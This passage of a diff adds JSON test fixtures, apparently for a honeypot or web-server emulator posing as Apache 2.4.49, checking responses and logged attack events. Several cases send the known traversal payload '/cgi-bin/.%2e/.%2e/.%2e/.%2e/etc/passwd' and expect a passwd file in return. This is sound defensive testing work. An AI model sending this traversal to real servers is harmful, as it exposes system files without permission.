+              "text/plain"
+            ]
+          ],
+          "body_equals": "root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nsvc-intranet:x:1000:1000:Intranet Service:/home/svc-intranet:/bin/bash\n"
+        },
+        "events": [
+          {
+            "type": "wt.http.path_traversal",
+            "count": 1,
+            "fields": {
+              "target_raw": "/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd",
+              "resolved_path": "/etc/passwd",
+              "method_raw": "GET"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [
+          "traversal_escape"
+        ],
+        "transitions": [
+          "T-001"
+        ],
+        "responses": [
+          "R-FILE-READ"
+        ]
+      },
+      "fixture_sha256": "1720b32a608455abac931d5570eaa0a6883052c33fae87c2ed1f12fd4036b576"
+    },
+    {
+      "id": "BD-014",
+      "kind": "boundaries",
+      "description": "PUT sur une cible de forme traversante : seule la méthode hors périmètre est retenue (405, unmatched), aucun événement d'attaque.",
+      "request": {
+        "method": "PUT",
+        "target": "/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "curl/8.5.0"
+          ],
+          [
+            "Content-Length",
+            "0"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 405,
+          "body_contains": [
+            "<title>405 Method Not Allowed</title>",
+            "Apache/2.4.49 (Unix)"
+          ]
+        },
+        "events": [
+          {
+            "type": "wt.http.unmatched",
+            "count": 1,
+            "fields": {
+              "target_raw": "/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd",
+              "method_raw": "PUT",
+              "user_agent": "curl/8.5.0"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [
+          "method_not_allowed"
+        ],
+        "transitions": [
+          "T-003"
+        ],
+        "responses": [
+          "R-405"
+        ]
+      },
+      "fixture_sha256": "9153c44acaa7e84781d3c948ae5b1a648ee65940623238c2e7afb461a13c0a80"
+    },
+    {
+      "id": "BD-015",
+      "kind": "boundaries",
+      "description": "HEAD sur la cible de traversée : méthode acceptée par traversal_escape, en-têtes de fichier et événement d'attaque (corps non asserté).",
+      "request": {
+        "method": "HEAD",
+        "target": "/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "curl/8.5.0"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 200,
+          "headers_contain": [
+            [
+              "Server",
+              "Apache/2.4.49 (Unix)"
+            ],
+            [
+              "Content-Type",
+              "text/plain"
+            ]
+          ]
+        },
+        "events": [
+          {
+            "type": "wt.http.path_traversal",
+            "count": 1,
+            "fields": {
+              "target_raw": "/cgi-bin/.%2e/.%2e/.%2e/.%2e/etc/passwd",
+              "resolved_path": "/etc/passwd",
+              "method_raw": "HEAD"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [
+          "traversal_escape"
+        ],
+        "transitions": [
+          "T-001"
+        ],
+        "responses": [
+          "R-FILE-READ"
+        ]
+      },
+      "fixture_sha256": "ebf5c3452de16faba181b1823cbfed83f084b293f7a586cf828f918b642f453f"
+    },
+    {
+      "id": "BD-016",
+      "kind": "boundaries",
+      "description": "Répertoire /cgi-bin/ suivi d'une chaîne de requête : la cible reste /cgi-bin/ (equals) et déclenche la page 403.",
+      "request": {
+        "method": "GET",
+        "target": "/cgi-bin/?v=1",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "curl/8.5.0"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 403,
+          "headers_contain": [
+            [
+              "Server",
+              "Apache/2.4.49 (Unix)"
+            ]
+          ],
+          "body_contains": [
+            "<title>403 Forbidden</title>",
+            "Apache/2.4.49 (Unix)"
+          ]
+        },
+        "events": [
+          {
+            "type": "wt.http.unmatched",
+            "count": 1,
+            "fields": {
+              "target_raw": "/cgi-bin/",
+              "method_raw": "GET",
+              "user_agent": "curl/8.5.0"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [
+          "alias_directory"
+        ],
+        "transitions": [
+          "T-002"
+        ],
+        "responses": [
+          "R-403"
+        ]
+      },
+      "fixture_sha256": "b0e0e7897b7d89c28f745840f01a5882e375e5dbf310593258759e731d6d1648"
+    },
+    {
+      "id": "FP-001",
+      "kind": "fingerprint",
+      "description": "Sonde de reconnaissance sur / : en-tête Server, page 404 Apache 2.4.49 et marqueurs de version cohérents.",
+      "request": {
+        "method": "GET",
+        "target": "/",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "Mozilla/5.0 (compatible; httpx)"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 404,
+          "headers_contain": [
+            [
+              "Server",
+              "Apache/2.4.49 (Unix)"
+            ]
+          ],
+          "body_contains": [
+            "<title>404 Not Found</title>",
+            "The requested URL was not found on this server.",
+            "Apache/2.4.49 (Unix)"
+          ]
+        },
+        "events": [
+          {
+            "type": "wt.http.unmatched",
+            "count": 1,
+            "fields": {
+              "target_raw": "/",
+              "method_raw": "GET",
+              "user_agent": "Mozilla/5.0 (compatible; httpx)"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": [
+          "R-404"
+        ]
+      },
+      "fixture_sha256": "4c6946b41f7a90e27d3724639349732ed27f39dd3ba3e3639f3b75fd43fbfc2e"
+    },
+    {
+      "id": "FP-002",
+      "kind": "fingerprint",
+      "description": "Répertoire /cgi-bin/ sans index : page 403 Forbidden cohérente, en-tête Server et événement de sonde.",
+      "request": {
+        "method": "GET",
+        "target": "/cgi-bin/",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "Mozilla/5.0 (compatible; httpx)"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 403,
+          "headers_contain": [
+            [
+              "Server",
+              "Apache/2.4.49 (Unix)"
+            ]
+          ],
+          "body_contains": [
+            "<title>403 Forbidden</title>",
+            "Apache/2.4.49 (Unix)"
+          ]
+        },
+        "events": [
+          {
+            "type": "wt.http.unmatched",
+            "count": 1,
+            "fields": {
+              "target_raw": "/cgi-bin/",
+              "method_raw": "GET",
+              "user_agent": "Mozilla/5.0 (compatible; httpx)"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [
+          "alias_directory"
+        ],
+        "transitions": [
+          "T-002"
+        ],
+        "responses": [
+          "R-403"
+        ]
+      },
+      "fixture_sha256": "d52e5c67f2bfe07cfb0d0a2a18567e0e1166ce34dd540e7493f99725210d8947"
+    },
+    {
+      "id": "FP-003",
+      "kind": "fingerprint",
+      "description": "Ressource par défaut /robots.txt servie par l'empreinte (fingerprint.default_resources) : corps synthétique exact et événement de repli.",
+      "request": {
+        "method": "GET",
+        "target": "/robots.txt",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "Mozilla/5.0 (compatible; httpx)"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 200,
+          "headers_contain": [
+            [
+              "Server",
+              "Apache/2.4.49 (Unix)"
+            ],
+            [
+              "Content-Type",
+              "text/plain"
+            ]
+          ],
+          "body_equals": "User-agent: *\nDisallow: /cgi-bin/\n"
+        },
+        "events": [
+          {
+            "type": "wt.http.unmatched",
+            "count": 1,
+            "fields": {
+              "target_raw": "/robots.txt",
+              "method_raw": "GET",
+              "user_agent": "Mozilla/5.0 (compatible; httpx)"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": []
+      },
+      "fixture_sha256": "7ada7ff054c6ce950a4e00828490911afab9b01f65da73dc2ac18b83a48fd3cb"
+    },
+    {
+      "id": "FP-004",
+      "kind": "fingerprint",
+      "description": "Ressource par défaut /favicon.ico : favicon ICO synthétique (écart assumé D22), vérifié par SHA-256 du corps.",
+      "request": {
+        "method": "GET",
+        "target": "/favicon.ico",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "Mozilla/5.0 (compatible; httpx)"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 200,
+          "headers_contain": [
+            [
+              "Server",
+              "Apache/2.4.49 (Unix)"
+            ],
+            [
+              "Content-Type",
+              "image/x-icon"
+            ]
+          ],
+          "body_sha256": "11cbf830db3e729fd94ef14e3d284ed540cd44d9697a013d87baed0976d0b205"
+        },
+        "events": [
+          {
+            "type": "wt.http.unmatched",
+            "count": 1,
+            "fields": {
+              "target_raw": "/favicon.ico",
+              "method_raw": "GET",
+              "user_agent": "Mozilla/5.0 (compatible; httpx)"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": []
+      },
+      "fixture_sha256": "bc4f97b57605bddd34fc32b35107d4ff2ecc99834f732da31b35a3fe0278e581"
+    },
+    {
+      "id": "FP-005",
+      "kind": "fingerprint",
+      "description": "Requête HTTP/1.0 sur / : acceptée, en-tête Server et page 404 cohérents.",
+      "request": {
+        "method": "GET",
+        "target": "/",
+        "http_version": "HTTP/1.0",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "Mozilla/5.0"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 404,
+          "headers_contain": [
+            [
+              "Server",
+              "Apache/2.4.49 (Unix)"
+            ]
+          ],
+          "body_contains": [
+            "<title>404 Not Found</title>",
+            "Apache/2.4.49 (Unix)"
+          ]
+        },
+        "events": [
+          {
+            "type": "wt.http.unmatched",
+            "count": 1,
+            "fields": {
+              "target_raw": "/",
+              "method_raw": "GET",
+              "user_agent": "Mozilla/5.0"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": [
+          "R-404"
+        ]
+      },
+      "fixture_sha256": "2b473205ed57f53f64d44d95b8391b85e346e0fe2a493458cc99d5e3d2516035"
+    },
+    {
+      "id": "FP-006",
+      "kind": "fingerprint",
+      "description": "HEAD sur /robots.txt : en-têtes de la ressource par défaut sans corps, événement de repli.",
+      "request": {
+        "method": "HEAD",
+        "target": "/robots.txt",
+        "http_version": "HTTP/1.1",
+        "headers": [
+          [
+            "Host",
+            "web-intranet-01"
+          ],
+          [
+            "User-Agent",
+            "Mozilla/5.0 (compatible; httpx)"
+          ]
+        ]
+      },
+      "expect": {
+        "response": {
+          "status": 200,
+          "headers_contain": [
+            [
+              "Server",
+              "Apache/2.4.49 (Unix)"
+            ],
+            [
+              "Content-Type",
+              "text/plain"
+            ]
+          ]
+        },
+        "events": [
+          {
+            "type": "wt.http.unmatched",
+            "count": 1,
+            "fields": {
+              "target_raw": "/robots.txt",
+              "method_raw": "HEAD",
+              "user_agent": "Mozilla/5.0 (compatible; httpx)"
+            }
+          }
+        ]
+      },
+      "covers": {
+        "matchers": [],
+        "transitions": [],
+        "responses": []
+      },
+      "fixture_sha256": "b6d725b580a4234a1b5f27429fd137b374a918b13ca96ecad05fc964722d2a5c"
+    }
+  ]
+}
